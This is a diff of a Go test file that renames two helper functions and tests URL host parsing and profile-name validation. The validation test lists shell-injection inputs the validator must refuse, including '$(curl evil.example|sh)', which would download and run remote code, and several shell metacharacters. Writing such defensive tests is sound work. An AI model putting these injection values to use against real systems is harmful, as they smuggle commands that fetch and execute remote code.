@@ -203,7 +203,7 @@ func TestHostOf(t *testing.T) {
 		"http://127.0.0.1:10081/":        "127.0.0.1",
 		"https://mail.example.com/path?": "mail.example.com",
 	} {
-		if got := hostOf(url); got != want {
+		if got := HostOf(url); got != want {
 			t.Errorf("hostOf(%q) = %q, want %q", url, got, want)
 		}
 	}
@@ -217,12 +217,12 @@ func TestAProfileNameIsSomethingAShellDoesNothingWith(t *testing.T) {
 	t.Parallel()
 
 	for _, name := range []string{"staging", "mail.example.com", "mail.example.com:8443", "[::1]", "work_2026"} {
-		if !isProfileName(name) {
+		if !IsProfileName(name) {
 			t.Errorf("%q was refused", name)
 		}
 	}
 	for _, name := range []string{"", "$(curl evil.example|sh)", "a;b", "a b", "`x`", "-flag", "a|b", "a&b"} {
-		if isProfileName(name) {
+		if IsProfileName(name) {
 			t.Errorf("%q was accepted", name)
 		}
 	}
